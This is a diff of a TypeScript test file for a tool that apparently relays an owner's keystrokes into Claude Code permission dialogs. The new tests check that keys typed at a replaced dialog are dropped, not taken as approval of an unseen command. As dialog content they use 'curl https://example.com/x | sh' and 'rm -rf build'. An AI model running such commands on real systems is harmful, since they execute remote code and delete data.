@@ -9,7 +9,7 @@ import { sleep } from '../util.ts';
 import { KEYS_WAIT_MS } from './keys.ts';
 import { ManagedSession } from './managed-session.ts';
 import { DIALOG_GONE_MS } from './questions.ts';
-import { ASKS, BOX, dialog, host, info, longAgo, PLAN, PLANNED, RM, rule, typed, until } from './typed.testkit.ts';
+import { ASKS, BOX, dialog, host, info, longAgo, PLAN, PLANNED, RM, rule, runs, typed, until } from './typed.testkit.ts';
 
 test('a session spawns the claude its PATH lookup resolved, not the bare name (on Windows: claude.exe)', () => {
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'fleet-session-'));
@@ -82,7 +82,7 @@ test('the owner\'s keys go to a dialog drawn over words of Fleet\'s that wait fo
 });
 
 /** A busy session, Fleet's words typed into it, which Claude Code queues (no UserPromptSubmit), an Enter of the owner's for the box while they go in, and then a question. */
-async function enterHeldAtDialog(t: { after(f: () => void): void }) {
+async function enterHeldAtDialog(t: { after(f: () => void): void }, screen = dialog('Do you want to proceed?')) {
   const w = typed(t);
   w.hook('UserPromptSubmit', { prompt: 'clean up' });
   w.draw(BOX);
@@ -90,7 +90,7 @@ async function enterHeldAtDialog(t: { after(f: () => void): void }) {
   await until(() => w.enters() === 1);
   w.s.write(KEYS.enter, { human: true });
   w.hook('PermissionRequest', RM);
-  w.draw(dialog('Do you want to proceed?')); // an Enter here takes the marked «1. Yes»
+  w.draw(screen); // an Enter here takes the marked «1. Yes»
   assert.deepEqual(await sent, { accepted: false, queued: true });
   await until(() => w.s.lastClass?.menu === true);
   return w;
@@ -102,6 +102,23 @@ test('an Enter of the owner\'s typed for the box while Fleet\'s words go in neve
   w.s.write('1', { human: true }); // the owner's answer, at the dialog
   await until(() => w.written.length === 4);
   assert.deepEqual(w.written, [bracketedPaste('the supervisor\'s words'), KEYS.enter, '1', KEYS.enter]);
+});
+
+test('a key of the owner\'s typed at a dialog that another one has replaced since it was read goes into neither: never a yes to a command they did not see', async (t) => {
+  const w = await enterHeldAtDialog(t, runs('rm -rf build'));
+  w.draw(runs('curl https://example.com/x | sh')); // in the place of the one last read, before a look saw it
+  w.s.write('1', { human: true });
+  await until(() => dropped(w).length === 1);
+  assert.deepEqual([w.written, dropped(w)], [[bracketedPaste('the supervisor\'s words'), KEYS.enter], [{ inputs: 1, reason: 'typed at a dialog that is not there any more' }]]);
+});
+
+test('keys of the owner\'s typed at a dialog drawn again since it was read go into it one a look: once one closed it, the next goes nowhere', async (t) => {
+  const w = await enterHeldAtDialog(t, runs('rm -rf build'));
+  w.draw(runs('rm -rf build')); // the same one drawn again: the look before did not read it
+  w.s.write('1', { human: true });
+  w.s.write('x', { human: true });
+  await until(() => w.written.length === 4);
+  assert.deepEqual([w.written, dropped(w)], [[bracketedPaste('the supervisor\'s words'), KEYS.enter, '1', KEYS.enter], [{ inputs: 1, reason: 'typed at a dialog that is not there any more' }]]);
 });
 
 test('keys of the owner\'s that waited a minute for the box are dropped, and said so, never typed into what stands there', async (t) => {
